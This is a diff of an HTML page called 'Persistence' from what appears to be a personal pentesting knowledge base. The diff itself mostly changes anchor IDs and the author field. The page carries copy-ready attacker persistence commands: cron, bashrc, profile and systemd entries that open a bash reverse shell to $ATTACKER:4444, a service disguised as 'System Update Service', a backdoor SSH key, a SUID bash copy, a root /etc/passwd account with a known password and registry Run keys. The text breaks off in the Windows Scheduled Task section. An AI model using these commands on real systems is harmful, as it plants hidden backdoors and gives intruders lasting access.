@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:23 -->
+<!-- 2026-12-01 Tue 20:37 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Persistence</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,28 +868,28 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org0a2a70f">1. Linux Persistence</a>
+<li><a href="#org69b74bc">1. Linux Persistence</a>
 <ul>
-<li><a href="#org0498efc">SSH Authorised Keys</a></li>
-<li><a href="#org1c61baa">Cron Job</a></li>
-<li><a href="#orga544371">SUID Backdoor (requires root)</a></li>
-<li><a href="#orgad51250">Bash RC / Profile</a></li>
-<li><a href="#org5522b31">Systemd Service (requires root)</a></li>
-<li><a href="#orga152ce3">/etc/passwd Backdoor</a></li>
+<li><a href="#org68ddbee">SSH Authorised Keys</a></li>
+<li><a href="#orgb458a49">Cron Job</a></li>
+<li><a href="#orga287f76">SUID Backdoor (requires root)</a></li>
+<li><a href="#orgc973ee3">Bash RC / Profile</a></li>
+<li><a href="#orgab324b5">Systemd Service (requires root)</a></li>
+<li><a href="#org3968723">/etc/passwd Backdoor</a></li>
 </ul>
 </li>
-<li><a href="#org0215257">2. Windows Persistence</a>
+<li><a href="#orgd4c5ae7">2. Windows Persistence</a>
 <ul>
-<li><a href="#org8f41b02">Registry Run Keys</a></li>
-<li><a href="#org4f3f164">Scheduled Task</a></li>
-<li><a href="#orgca6dcf3">New Local Admin User</a></li>
-<li><a href="#org785d741">Windows Service</a></li>
-<li><a href="#org630624f">Startup Folder</a></li>
-<li><a href="#orgfa166b4">Golden Ticket (AD — post DCSync)</a></li>
+<li><a href="#org2ccbc9b">Registry Run Keys</a></li>
+<li><a href="#orgda7e384">Scheduled Task</a></li>
+<li><a href="#org84f599a">New Local Admin User</a></li>
+<li><a href="#org119dbdc">Windows Service</a></li>
+<li><a href="#orge6dc569">Startup Folder</a></li>
+<li><a href="#org1392342">Golden Ticket (AD — post DCSync)</a></li>
 </ul>
 </li>
-<li><a href="#org9429dfd">3. Payload Generation</a></li>
-<li><a href="#org7c7f101">Tips</a></li>
+<li><a href="#orgbc55e63">3. Payload Generation</a></li>
+<li><a href="#org5876c1f">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -925,29 +907,30 @@ Related: <a href="20260214T085940--post-exploitation__concept_cybersecurity.html
          <a href="20260314T005758--windows-privilege-escalation__concept_cybersecurity.html">Windows Privilege Escalation</a>
          <a href="20260206T060726--reverse-shell__concept_cybersecurity.html">Reverse Shell</a>
          <a href="20260314T005736--msfvenom__cybersecurity_tool.html">Msfvenom</a>
+         <a href="20260806T220000--wmi-cim-repository-forensics-and-persistence__cybersecurity_pentesting_technique.html">WMI/CIM Repository Forensics and Persistence</a>
 </p>
-<div id="outline-container-org0a2a70f" class="outline-2">
-<h2 id="org0a2a70f">1. Linux Persistence</h2>
-<div class="outline-text-2" id="text-org0a2a70f">
+<div id="outline-container-org69b74bc" class="outline-2">
+<h2 id="org69b74bc">1. Linux Persistence</h2>
+<div class="outline-text-2" id="text-org69b74bc">
 </div>
-<div id="outline-container-org0498efc" class="outline-3">
-<h3 id="org0498efc">SSH Authorised Keys</h3>
-<div class="outline-text-3" id="text-org0498efc">
+<div id="outline-container-org68ddbee" class="outline-3">
+<h3 id="org68ddbee">SSH Authorised Keys</h3>
+<div class="outline-text-3" id="text-org68ddbee">
 <p>
 Silently add attacker public key — survives reboots, no password
 needed, hard to detect without auditing authorised<sub>keys</sub> files.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_3f578745efc647ea88126e15e2527f9a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b0f29690827b447582f5515dbb4548a4>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_3f578745efc647ea88126e15e2527f9a=document.querySelector('button[name=btn_3f578745efc647ea88126e15e2527f9a]');
-copyBtnbtn_3f578745efc647ea88126e15e2527f9a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Generate key pair on attacker\nssh-keygen -t rsa -b 4096 -f backdoor -N \"\"\n\n# Add public key to target\necho \"$(cat backdoor.pub)\" >> /home/user/.ssh/authorized_keys\n# or for root\necho \"$(cat backdoor.pub)\" >> /root/.ssh/authorized_keys\n\n# Connect back\nssh -i backdoor user@$TARGET\n`);copyBtnbtn_3f578745efc647ea88126e15e2527f9a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3f578745efc647ea88126e15e2527f9a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_b0f29690827b447582f5515dbb4548a4=document.querySelector('button[name=btn_b0f29690827b447582f5515dbb4548a4]');
+copyBtnbtn_b0f29690827b447582f5515dbb4548a4.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Generate key pair on attacker\nssh-keygen -t rsa -b 4096 -f backdoor -N \"\"\n\n# Add public key to target\necho \"$(cat backdoor.pub)\" >> /home/user/.ssh/authorized_keys\n# or for root\necho \"$(cat backdoor.pub)\" >> /root/.ssh/authorized_keys\n\n# Connect back\nssh -i backdoor user@$TARGET\n`);copyBtnbtn_b0f29690827b447582f5515dbb4548a4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b0f29690827b447582f5515dbb4548a4.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Generate key pair on attacker
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Generate key pair on attacker
 </span>ssh-keygen -t rsa -b 4096 -f backdoor -N <span style="color: var(--clr-string); background-color: var(--bg-string);">""</span>
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Add public key to target
@@ -957,23 +940,23 @@ let res = copyTextToClipboard(`# Generate key pair on attacker\nssh-keygen -t rs
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Connect back
 </span>ssh -i backdoor user@$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">TARGET</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org1c61baa" class="outline-3">
-<h3 id="org1c61baa">Cron Job</h3>
-<div class="outline-text-3" id="text-org1c61baa">
+<div id="outline-container-orgb458a49" class="outline-3">
+<h3 id="orgb458a49">Cron Job</h3>
+<div class="outline-text-3" id="text-orgb458a49">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_fee72c07665d4262a6010c8a40d0d41d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_32dd98479b1e4cba9d5cde5a0a1e6ec0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_fee72c07665d4262a6010c8a40d0d41d=document.querySelector('button[name=btn_fee72c07665d4262a6010c8a40d0d41d]');
-copyBtnbtn_fee72c07665d4262a6010c8a40d0d41d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Add reverse shell to crontab — runs every minute\n(crontab -l 2>/dev/null; echo \"* * * * * bash -c 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1'\") | crontab -\n\n# System-wide cron (requires root)\necho \"* * * * * root bash -c 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1'\" >> /etc/crontab\n\n# Drop script in cron directory\necho '#!/bin/bash' > /etc/cron.d/backdoor\necho \"* * * * * root /tmp/.backdoor\" >> /etc/cron.d/backdoor\n`);copyBtnbtn_fee72c07665d4262a6010c8a40d0d41d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_fee72c07665d4262a6010c8a40d0d41d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_32dd98479b1e4cba9d5cde5a0a1e6ec0=document.querySelector('button[name=btn_32dd98479b1e4cba9d5cde5a0a1e6ec0]');
+copyBtnbtn_32dd98479b1e4cba9d5cde5a0a1e6ec0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Add reverse shell to crontab — runs every minute\n(crontab -l 2>/dev/null; echo \"* * * * * bash -c 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1'\") | crontab -\n\n# System-wide cron (requires root)\necho \"* * * * * root bash -c 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1'\" >> /etc/crontab\n\n# Drop script in cron directory\necho '#!/bin/bash' > /etc/cron.d/backdoor\necho \"* * * * * root /tmp/.backdoor\" >> /etc/cron.d/backdoor\n`);copyBtnbtn_32dd98479b1e4cba9d5cde5a0a1e6ec0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_32dd98479b1e4cba9d5cde5a0a1e6ec0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Add reverse shell to crontab &#8212; runs every minute
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Add reverse shell to crontab &#8212; runs every minute
 </span>(crontab -l 2&gt;/dev/null; <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"* * * * * bash -c 'bash -i &gt;&amp; /dev/tcp/$ATTACKER/4444 0&gt;&amp;1'"</span>) | crontab -
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">System-wide cron (requires root)
@@ -982,65 +965,65 @@ let res = copyTextToClipboard(`# Add reverse shell to crontab — runs every min
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Drop script in cron directory
 </span><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'#!/bin/bash'</span> &gt; /etc/cron.d/backdoor
 <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"* * * * * root /tmp/.backdoor"</span> &gt;&gt; /etc/cron.d/backdoor
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orga544371" class="outline-3">
-<h3 id="orga544371">SUID Backdoor (requires root)</h3>
-<div class="outline-text-3" id="text-orga544371">
+<div id="outline-container-orga287f76" class="outline-3">
+<h3 id="orga287f76">SUID Backdoor (requires root)</h3>
+<div class="outline-text-3" id="text-orga287f76">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_53b5555342c14f978a04305937c720f2>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_eb08d5532e664bc9a529c4829a13b6b8>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_53b5555342c14f978a04305937c720f2=document.querySelector('button[name=btn_53b5555342c14f978a04305937c720f2]');
-copyBtnbtn_53b5555342c14f978a04305937c720f2.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Copy bash and set SUID — accessible by any user\ncp /bin/bash /tmp/.bash\nchmod +s /tmp/.bash\n\n# Execute\n/tmp/.bash -p    # -p preserves EUID (root)\n`);copyBtnbtn_53b5555342c14f978a04305937c720f2.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_53b5555342c14f978a04305937c720f2.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_eb08d5532e664bc9a529c4829a13b6b8=document.querySelector('button[name=btn_eb08d5532e664bc9a529c4829a13b6b8]');
+copyBtnbtn_eb08d5532e664bc9a529c4829a13b6b8.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Copy bash and set SUID — accessible by any user\ncp /bin/bash /tmp/.bash\nchmod +s /tmp/.bash\n\n# Execute\n/tmp/.bash -p    # -p preserves EUID (root)\n`);copyBtnbtn_eb08d5532e664bc9a529c4829a13b6b8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_eb08d5532e664bc9a529c4829a13b6b8.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Copy bash and set SUID &#8212; accessible by any user
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Copy bash and set SUID &#8212; accessible by any user
 </span>cp /bin/bash /tmp/.bash
 chmod +s /tmp/.bash
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Execute
 </span>/tmp/.bash -p    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">-p preserves EUID (root)</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgad51250" class="outline-3">
-<h3 id="orgad51250">Bash RC / Profile</h3>
-<div class="outline-text-3" id="text-orgad51250">
+<div id="outline-container-orgc973ee3" class="outline-3">
+<h3 id="orgc973ee3">Bash RC / Profile</h3>
+<div class="outline-text-3" id="text-orgc973ee3">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_bc8a325a4ba94c76b265109d418fac28>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_62ae882088b74890a0fedc9d48ba0dde>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_bc8a325a4ba94c76b265109d418fac28=document.querySelector('button[name=btn_bc8a325a4ba94c76b265109d418fac28]');
-copyBtnbtn_bc8a325a4ba94c76b265109d418fac28.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Fires when target user opens a new shell\necho 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1' >> ~/.bashrc\necho 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1' >> ~/.bash_profile\necho 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1' >> /etc/profile  # all users, needs root\n`);copyBtnbtn_bc8a325a4ba94c76b265109d418fac28.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_bc8a325a4ba94c76b265109d418fac28.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_62ae882088b74890a0fedc9d48ba0dde=document.querySelector('button[name=btn_62ae882088b74890a0fedc9d48ba0dde]');
+copyBtnbtn_62ae882088b74890a0fedc9d48ba0dde.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Fires when target user opens a new shell\necho 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1' >> ~/.bashrc\necho 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1' >> ~/.bash_profile\necho 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1' >> /etc/profile  # all users, needs root\n`);copyBtnbtn_62ae882088b74890a0fedc9d48ba0dde.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_62ae882088b74890a0fedc9d48ba0dde.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Fires when target user opens a new shell
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Fires when target user opens a new shell
 </span><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'bash -i &gt;&amp; /dev/tcp/$ATTACKER/4444 0&gt;&amp;1'</span> &gt;&gt; ~/.bashrc
 <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'bash -i &gt;&amp; /dev/tcp/$ATTACKER/4444 0&gt;&amp;1'</span> &gt;&gt; ~/.bash_profile
 <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'bash -i &gt;&amp; /dev/tcp/$ATTACKER/4444 0&gt;&amp;1'</span> &gt;&gt; /etc/profile  <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">all users, needs root</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org5522b31" class="outline-3">
-<h3 id="org5522b31">Systemd Service (requires root)</h3>
-<div class="outline-text-3" id="text-org5522b31">
+<div id="outline-container-orgab324b5" class="outline-3">
+<h3 id="orgab324b5">Systemd Service (requires root)</h3>
+<div class="outline-text-3" id="text-orgab324b5">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_73ad347536e14262a7d4109106a92a52>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b3103d9e6d404b859bfd8df4c1cf24ba>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_73ad347536e14262a7d4109106a92a52=document.querySelector('button[name=btn_73ad347536e14262a7d4109106a92a52]');
-copyBtnbtn_73ad347536e14262a7d4109106a92a52.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`cat > /etc/systemd/system/backdoor.service << EOF\n[Unit]\nDescription=System Update Service\n\n[Service]\nExecStart=/bin/bash -c 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1'\nRestart=always\nRestartSec=60\n\n[Install]\nWantedBy=multi-user.target\nEOF\n\nsystemctl enable backdoor.service\nsystemctl start backdoor.service\n`);copyBtnbtn_73ad347536e14262a7d4109106a92a52.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_73ad347536e14262a7d4109106a92a52.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_b3103d9e6d404b859bfd8df4c1cf24ba=document.querySelector('button[name=btn_b3103d9e6d404b859bfd8df4c1cf24ba]');
+copyBtnbtn_b3103d9e6d404b859bfd8df4c1cf24ba.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`cat > /etc/systemd/system/backdoor.service << EOF\n[Unit]\nDescription=System Update Service\n\n[Service]\nExecStart=/bin/bash -c 'bash -i >& /dev/tcp/$ATTACKER/4444 0>&1'\nRestart=always\nRestartSec=60\n\n[Install]\nWantedBy=multi-user.target\nEOF\n\nsystemctl enable backdoor.service\nsystemctl start backdoor.service\n`);copyBtnbtn_b3103d9e6d404b859bfd8df4c1cf24ba.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b3103d9e6d404b859bfd8df4c1cf24ba.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">cat &gt; /etc/systemd/system/backdoor.service &lt;&lt; EOF<span style="color: #2fafff;">
+<pre class="src src-shell"><code>cat &gt; /etc/systemd/system/backdoor.service &lt;&lt; EOF<span style="color: #2fafff;">
 [Unit]
 Description=System Update Service
 
@@ -1055,54 +1038,54 @@ EOF
 </span>
 systemctl enable backdoor.service
 systemctl start backdoor.service
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orga152ce3" class="outline-3">
-<h3 id="orga152ce3">/etc/passwd Backdoor</h3>
-<div class="outline-text-3" id="text-orga152ce3">
+<div id="outline-container-org3968723" class="outline-3">
+<h3 id="org3968723">/etc/passwd Backdoor</h3>
+<div class="outline-text-3" id="text-org3968723">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_403d3d9c23c0467894579fff6542c28a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ee8e1f53789d447f9e8401b92a34c323>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_403d3d9c23c0467894579fff6542c28a=document.querySelector('button[name=btn_403d3d9c23c0467894579fff6542c28a]');
-copyBtnbtn_403d3d9c23c0467894579fff6542c28a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Add new root-equivalent user with known password\nopenssl passwd -1 -salt xyz backdoor123\n\necho 'backdoor:$1$xyz$<hash>:0:0:root:/root:/bin/bash' >> /etc/passwd\n\nsu backdoor\n`);copyBtnbtn_403d3d9c23c0467894579fff6542c28a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_403d3d9c23c0467894579fff6542c28a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ee8e1f53789d447f9e8401b92a34c323=document.querySelector('button[name=btn_ee8e1f53789d447f9e8401b92a34c323]');
+copyBtnbtn_ee8e1f53789d447f9e8401b92a34c323.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Add new root-equivalent user with known password\nopenssl passwd -1 -salt xyz backdoor123\n\necho 'backdoor:$1$xyz$<hash>:0:0:root:/root:/bin/bash' >> /etc/passwd\n\nsu backdoor\n`);copyBtnbtn_ee8e1f53789d447f9e8401b92a34c323.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ee8e1f53789d447f9e8401b92a34c323.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Add new root-equivalent user with known password
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Add new root-equivalent user with known password
 </span>openssl passwd -1 -salt xyz backdoor123
 
 <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">echo</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'backdoor:$1$xyz$&lt;hash&gt;:0:0:root:/root:/bin/bash'</span> &gt;&gt; /etc/passwd
 
 su backdoor
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org0215257" class="outline-2">
-<h2 id="org0215257">2. Windows Persistence</h2>
-<div class="outline-text-2" id="text-org0215257">
+<div id="outline-container-orgd4c5ae7" class="outline-2">
+<h2 id="orgd4c5ae7">2. Windows Persistence</h2>
+<div class="outline-text-2" id="text-orgd4c5ae7">
 </div>
-<div id="outline-container-org8f41b02" class="outline-3">
-<h3 id="org8f41b02">Registry Run Keys</h3>
-<div class="outline-text-3" id="text-org8f41b02">
+<div id="outline-container-org2ccbc9b" class="outline-3">
+<h3 id="org2ccbc9b">Registry Run Keys</h3>
+<div class="outline-text-3" id="text-org2ccbc9b">
 <p>
 Execute payload on every user login:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2c31211a153347dc9937453b8b32407a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_16c5b9897925409b9b694b0f2a18c7f1>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_2c31211a153347dc9937453b8b32407a=document.querySelector('button[name=btn_2c31211a153347dc9937453b8b32407a]');
-copyBtnbtn_2c31211a153347dc9937453b8b32407a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Current user\nreg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run \\\n  /v Backdoor /t REG_SZ \\\n  /d \"C:\\Windows\\Temp\\shell.exe\" /f\n\n# All users (requires admin)\nreg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run \\\n  /v Backdoor /t REG_SZ \\\n  /d \"C:\\Windows\\Temp\\shell.exe\" /f\n`);copyBtnbtn_2c31211a153347dc9937453b8b32407a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2c31211a153347dc9937453b8b32407a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_16c5b9897925409b9b694b0f2a18c7f1=document.querySelector('button[name=btn_16c5b9897925409b9b694b0f2a18c7f1]');
+copyBtnbtn_16c5b9897925409b9b694b0f2a18c7f1.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Current user\nreg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run \\\n  /v Backdoor /t REG_SZ \\\n  /d \"C:\\Windows\\Temp\\shell.exe\" /f\n\n# All users (requires admin)\nreg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run \\\n  /v Backdoor /t REG_SZ \\\n  /d \"C:\\Windows\\Temp\\shell.exe\" /f\n`);copyBtnbtn_16c5b9897925409b9b694b0f2a18c7f1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_16c5b9897925409b9b694b0f2a18c7f1.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Current user
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Current user
 </span>reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run <span style="color: #2fafff;">\</span>
   /v Backdoor /t REG_SZ <span style="color: #2fafff;">\</span>
   /d <span style="color: var(--clr-string); background-color: var(--bg-string);">"C:\Windows\Temp\shell.exe"</span> /f
@@ -1111,23 +1094,23 @@ let res = copyTextToClipboard(`# Current user\nreg add HKCU\\Software\\Microsoft
 </span>reg add HKLM\Software\Microsoft\Windows\CurrentVersion\Run <span style="color: #2fafff;">\</span>
   /v Backdoor /t REG_SZ <span style="color: #2fafff;">\</span>
   /d <span style="color: var(--clr-string); background-color: var(--bg-string);">"C:\Windows\Temp\shell.exe"</span> /f
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org4f3f164" class="outline-3">
-<h3 id="org4f3f164">Scheduled Task</h3>
-<div class="outline-text-3" id="text-org4f3f164">
+<div id="outline-container-orgda7e384" class="outline-3">
+<h3 id="orgda7e384">Scheduled Task</h3>
+<div class="outline-text-3" id="text-orgda7e384">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f904c14384084143bea9b9cbf414be54>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_5716cb80007b43f0946fa64ca695c1d1>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f904c14384084143bea9b9cbf414be54=document.querySelector('button[name=btn_f904c14384084143bea9b9cbf414be54]');
-copyBtnbtn_f904c14384084143bea9b9cbf414be54.addEventListener('click', function(event) {
